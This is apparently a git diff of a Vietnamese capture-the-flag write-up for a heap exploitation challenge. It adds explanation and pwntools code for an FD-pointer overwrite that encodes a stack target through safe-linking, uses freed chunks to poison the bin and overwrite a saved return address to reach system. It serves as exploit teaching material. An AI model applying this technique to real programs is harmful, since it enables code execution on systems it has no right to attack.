@@ -768,17 +768,34 @@ log.info('libc leak: '+hex(libc_leak))
 
 # 3. FD POINTER OVERWRITE
 
-Khi đã có địa chỉ stack thì có thể tính offet đến saved rip. Sau đó mã hóa giá trị rồi đưa vào pd pointer.
-
 Safe-linking -> fake chunk -> overwrite saved rip -> system
+
+Khi đã có địa chỉ stack thì có thể tính offet đến saved rip. 
+
+<img width="731" height="370" alt="image" src="https://github.com/user-attachments/assets/453b113a-946b-4ce0-88a1-21dc18ab9062" />
+
+Địa chỉ mà ta leak được là rbp của main. Để có số bytes nhập được đủ lớn cho payload thì lấy địa chỉ bên trên cho nhập name trước rồi đưa payload vào description.
+Lấy vị trí rbp-0x10 để căn đúng địa chỉ chia hết cho 0x10.
+
+Bây giờ free thêm 1 chunk nữa để đẩy cho bins có 2 phần tử hợp lệ:
 
 ```py
 p.sendlineafter(b'>',b'2')
 p.sendlineafter(b'>',b'0')
+```
 
+<img width="661" height="283" alt="image" src="https://github.com/user-attachments/assets/1a4d425c-25ba-4bbf-999b-98cc892463a0" />
+
+Sau đó 
+```py
 pos=heap_leak+0x2f0
 target=stack_leak-0x10
 xor=target^(pos>>12)
+
+p.sendlineafter(b'>',b'3')
+p.sendlineafter(b'>',b'0')
+p.sendlineafter(b'>',p64(xor))
+p.sendlineafter(b'>',b'a')
 ```
 
 # RESULT
